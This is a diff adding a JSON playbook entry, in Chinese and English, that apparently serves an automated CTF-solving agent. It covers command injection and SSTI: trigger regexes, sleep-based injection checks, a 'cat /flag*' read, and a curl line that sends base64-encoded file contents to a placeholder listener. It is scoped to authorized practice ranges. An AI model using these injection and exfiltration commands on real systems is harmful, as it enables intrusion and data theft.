@@ -1,0 +1,26 @@
+{
+  "id": "web-command-injection-blind-out",
+  "title": "命令注入：先确认回显通道，再决定盲注还是直接读文件",
+  "category": "web-command-injection",
+  "tags": ["web", "命令注入", "rce", "ssti", "ping", "回显", "盲注", "dnslog"],
+  "triggers": [
+    "ping\\s+-c",
+    "\\bexec\\b",
+    "\\bsystem\\b",
+    "shell_exec",
+    "命令注入",
+    "\\|\\s*whoami",
+    "&&\\s*id"
+  ],
+  "skill": "command-template-injection",
+  "budget": 4,
+  "playbook": [
+    "用无副作用的判据确认注入：;sleep 3 或 |sleep 3，比较耗时；不要一开始就 cat /flag",
+    "确认回显后先 id && ls / && cat /flag*，一次命令拿全信息",
+    "无回显时改用外带：curl http://<你的监听>/?x=$(cat /flag | base64)，或用 DNS 日志",
+    "SSTI 分支：先 {{7*7}} / ${7*7} 判模板引擎，再按引擎选 payload，禁止直接上 RCE 链"
+  ],
+  "lesson": "命令注入的步数浪费主要来自“先猜 payload 再想判据”。正确顺序是：先用 sleep 确认注入与回显通道，再用一条命令同时列出目录与读取候选 flag 文件；无回显才转外带（HTTP/DNS），而不是不断换分隔符。",
+  "applicability": "授权靶场中的命令注入/SSTI 题；只做读取类操作，不写文件、不反弹长期 shell。",
+  "status": "curated"
+}
